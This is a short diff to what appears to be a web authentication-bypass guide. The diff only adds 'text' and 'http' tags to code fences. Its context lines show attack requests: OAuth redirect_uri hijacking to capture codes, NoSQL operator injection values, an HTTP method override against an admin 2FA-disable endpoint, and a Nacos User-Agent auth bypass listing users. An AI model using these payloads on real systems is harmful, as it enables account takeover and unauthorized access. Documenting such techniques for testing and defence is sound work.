@@ -36,7 +36,7 @@ identity before issuing creds.
 - After IdP auth, code redirected to attacker URI → capture code, exchange for
   session
 
-```
+```text
 # Original:
 GET /oauth/authorize?redirect_uri=https://internal.target.example.com/callback
 
@@ -70,7 +70,7 @@ query operator. Also test: `{"$gt": ""}`, `{"$regex": ".*"}`.
 
 Reset flows enforce complexity on frontend form but not API:
 
-```
+```http
 POST /api/setpassword
 {"password": "a"}  // Single character accepted by API even though form requires 8+
 ```
@@ -82,7 +82,7 @@ policy is client-side only.
 
 ## Technique 5: HTTP Method Override
 
-```
+```http
 GET /admin/disable-2fa?_method=POST
 # Or with header:
 POST /admin/disable-2fa
@@ -103,7 +103,7 @@ around method-specific access controls.
 
 **Vulnerability:** Requests with `User-Agent: Nacos-Server` skip auth checks.
 
-```
+```http
 GET /nacos/v1/auth/users?pageNo=1&pageSize=9&search=accurate
 User-Agent: Nacos-Server
 ```
